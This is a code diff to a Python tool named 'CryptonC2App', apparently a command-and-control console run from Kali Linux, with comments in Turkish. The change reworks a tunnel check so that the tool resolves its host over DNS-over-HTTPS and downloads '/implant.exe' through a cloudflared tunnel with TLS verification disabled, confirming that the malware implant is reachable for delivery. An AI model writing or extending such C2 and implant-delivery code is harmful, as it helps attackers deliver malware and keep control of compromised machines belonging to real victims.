@@ -982,14 +982,33 @@ class CryptonC2App:
         return data.partition(b"\r\n\r\n")[2]
 
     def _verify_tunnel(self, host):
-        """Tüneli disaridan test eder (system DNS + DoH yedegi ile)."""
+        """Tüneli disaridan test eder — once DoH+IP (system DNS'e hic
+        bagimli degil), olmazsa normal yol."""
         import time as _t
+        _t.sleep(2)
+        try:
+            ip = self._doh_resolve(host)
+            if not ip:
+                self.log(f"⚠ DoH bile cozumlemedi — Kali'de internet yok "
+                         f"olabilir.")
+                return
+            self.log(f"ℹ {host} -> {ip} (DoH)")
+            body = self._https_get(ip, host, "/implant.exe")
+            if len(body) > 1000:
+                self.log(f"✅ TÜNEL DOĞRULANDI: https://{host}/implant.exe "
+                         f"({len(body)} bayt)")
+            else:
+                self.log(f"⚠ tünel cevap verdi ama içerik boş "
+                         f"({len(body)} bayt)")
+            return
+        except Exception as e:
+            self.log(f"⚠ DoH yolu basarisiz: {e} — normal yolu deniyorum...")
         ctx = ssl.create_default_context()
         ctx.check_hostname = False
         ctx.verify_mode = ssl.CERT_NONE
         last_err = None
-        for attempt in range(5):
-            _t.sleep(3 if attempt == 0 else 2)
+        for attempt in range(3):
+            _t.sleep(2)
             try:
                 with urllib.request.urlopen(
                         f"https://{host}:443/implant.exe", timeout=15,
@@ -998,24 +1017,9 @@ class CryptonC2App:
                 if len(data) > 1000:
                     self.log(f"✅ TÜNEL DOĞRULANDI: https://{host}/implant.exe "
                              f"({len(data)} bayt)")
-                else:
-                    self.log(f"⚠ tünel cevap verdi ama içerik boş "
-                             f"({len(data)} bayt)")
                 return
             except Exception as e:
                 last_err = e
-        # DNS yedegi: DoH ile IP bul, IP'ye SNI'li HTTPS at
-        try:
-            ip = self._doh_resolve(host)
-            if ip:
-                self.log(f"ℹ system DNS basarisiz → DoH ile cozuldu: {ip}")
-                body = self._https_get(ip, host, "/implant.exe")
-                if len(body) > 1000:
-                    self.log(f"✅ TÜNEL DOĞRULANDI (DoH): https://{host}"
-                             f"/implant.exe ({len(body)} bayt)")
-                    return
-        except Exception as e:
-            last_err = e
         self.log(f"⚠ TÜNEL TESTİ BAŞARISIZ: {last_err} — cloudflared "
                  f"penceresini kontrol et; gerekirse butona tekrar bas.")
 
